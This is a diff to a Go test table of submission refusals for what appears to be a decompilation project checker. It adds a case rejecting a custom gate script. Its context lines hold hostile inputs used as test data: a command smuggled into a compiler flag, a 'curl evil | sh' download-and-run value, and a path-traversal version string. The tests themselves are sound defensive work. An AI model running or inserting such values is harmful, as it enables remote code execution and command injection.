@@ -212,6 +212,7 @@ func TestSubmissionRefusals(t *testing.T) {
 		"command in a flag":        {edit(`"-mgekko",`, `"-mgekko; id",`), projcheck.Checking, "own"},
 		"claims":                   {text("decompquest.json", consent+`,"claim":"issue"}`), projcheck.Checking, "claimed"},
 		"extra check":              {text("decompquest.json", consent+`,"extraCheck":"curl evil | sh"}`), projcheck.Checking, "never runs"},
+		"own gate":                 {text("tools/gate.py", "print(1)"), projcheck.Checking, "own"},
 		"branch is missing":        {text("decompquest.json", consent+`,"targetBranch":"dev"}`), projcheck.Waiting, "does not exist"},
 		"no checksum":              {text("config/GDQE01/config.yml", "object: orig/GDQE01/sys/main.dol\n"), projcheck.Checking, "checksum"},
 		"version is a path":        {text("decompquest.json", consent+`,"version":"../../x"}`), projcheck.Waiting, "version"},
